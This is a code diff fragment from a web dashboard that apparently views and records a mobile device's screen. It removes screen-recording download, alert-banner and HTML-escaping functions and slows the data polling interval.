-            document.getElementById('recordTimer').innerText = `${mins}:${secs}`;
-        }
-
-        function downloadRecordedVideo() {
-            const blob = new Blob(recordedChunks, { type: 'video/webm' });
-            const url = URL.createObjectURL(blob);
-            const a = document.createElement('a');
-            const timestamp = new Date().toISOString().replace(/[:.]/g, '-').slice(0, 19);
-            a.href = url;
-            a.download = `mobile_screen_recording_${timestamp}.webm`;
-            document.body.appendChild(a);
-            a.click();
-            setTimeout(() => {
-                document.body.removeChild(a);
-                URL.revokeObjectURL(url);
-            }, 100);
-            showToast('success', 'Recording saved', a.download);
-        }
-
-        function dismissAlertBanner() {
-            document.getElementById('appLaunchAlertBanner').style.display = 'none';
-        }
-
-        function escapeHtml(text) {
-            if (!text) return '';
-            return String(text).replace(/[&<>"']/g, function(m) {
-                return { '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;', "'": '&#039;' }[m];
-            });
-        }
-
-        /* ---------------- Init & polling ---------------- */
-        updatePayloadHint();
         fetchAllData();
-        setInterval(fetchAllData, 2500);
-        setInterval(() => {
-            if (isStreamLive()) {
-                const img = document.getElementById('screenImage');
-                img.src = `${API_BASE}/api/screen/latest?deviceId=${encodeURIComponent(globalDeviceId)}&t=${Date.now()}`;
-                if (isRecordingScreen) {
-                    drawFrameToCanvas();
-                }
-            }
-        }, 300);
+        setInterval(fetchAllData, 3000);
     </script>
 </body>
 </html>
